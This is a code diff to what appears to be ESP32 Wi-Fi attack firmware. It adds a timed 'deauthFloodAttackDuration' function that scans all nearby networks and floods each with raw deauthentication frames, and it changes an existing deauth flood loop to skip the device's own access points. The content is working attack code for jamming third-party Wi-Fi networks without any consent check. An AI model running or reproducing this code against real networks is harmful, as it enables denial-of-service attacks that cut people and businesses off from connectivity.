@@ -412,8 +412,19 @@ ScanNets:
     uint16_t count = 0;
     uint8_t channel = 0;
     drawMainBorderWithTitle("Deauth Flood");
+    
+    // Get the SSIDs of our own access points to avoid attacking them
+    String current_ap_ssid = WiFi.softAPSSID();
+
     while (true) {
         for (const auto &record : ap_records) {
+            String scanned_ssid = String((char*)record.ssid);
+
+            // If the scanned SSID matches our current AP or the attack AP, skip it
+            if (scanned_ssid == current_ap_ssid || scanned_ssid == WIFI_ATK_NAME) {
+                continue; 
+            }
+
             channel = record.primary;
             wsl_bypasser_send_raw_frame(&record, record.primary); // Sets channel to the same AP
             tft.setCursor(10, tftHeight - 45);
@@ -1053,4 +1064,53 @@ void beaconAttack() {
         }
     }
     wifi_atk_unsetWifi();
+}
+
+void deauthFloodAttackDuration(uint32_t duration_s) {
+    if (!wifi_atk_setWifi()) return;
+
+    // Scan for networks once at the beginning
+    int nets = WiFi.scanNetworks(false, showHiddenNetworks);
+    ap_records.clear();
+    for (int i = 0; i < nets; i++) {
+        wifi_ap_record_t record;
+        memset(&record, 0, sizeof(record));
+        memcpy(record.bssid, WiFi.BSSID(i), 6);
+        record.primary = static_cast<uint8_t>(WiFi.channel(i));
+        if (strlen(WiFi.SSID(i).c_str()) > 0) {
+            strncpy((char *)record.ssid, WiFi.SSID(i).c_str(), sizeof(record.ssid) - 1);
+            record.ssid[sizeof(record.ssid) - 1] = '\0';
+        } else {
+            record.ssid[0] = '\0';
+        }
+        ap_records.push_back(record);
+    }
+
+    memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+    String current_ap_ssid = WiFi.softAPSSID();
+    
+    uint32_t startTime = millis();
+    uint32_t duration_ms = duration_s * 1000;
+
+    serialDevice->println("Starting deauth flood for " + String(duration_s) + " seconds on " + String(ap_records.size()) + " networks.");
+
+    while (millis() - startTime < duration_ms) {
+        for (const auto &record : ap_records) {
+            String scanned_ssid = String((char*)record.ssid);
+            if (scanned_ssid == current_ap_ssid || scanned_ssid == WIFI_ATK_NAME) {
+                continue;
+            }
+
+            esp_wifi_set_channel(record.primary, WIFI_SECOND_CHAN_NONE);
+            
+            // The original function sends 3 frames per call.
+            send_raw_frame(deauth_frame, sizeof(deauth_frame_default));
+            vTaskDelay(2 / portTICK_PERIOD_MS); // Small delay between bursts
+        }
+        // Check if time is up after cycling through all targets
+        if (millis() - startTime > duration_ms) break;
+    }
+
+    wifi_atk_unsetWifi();
+    serialDevice->println("Deauth flood finished.");
 }
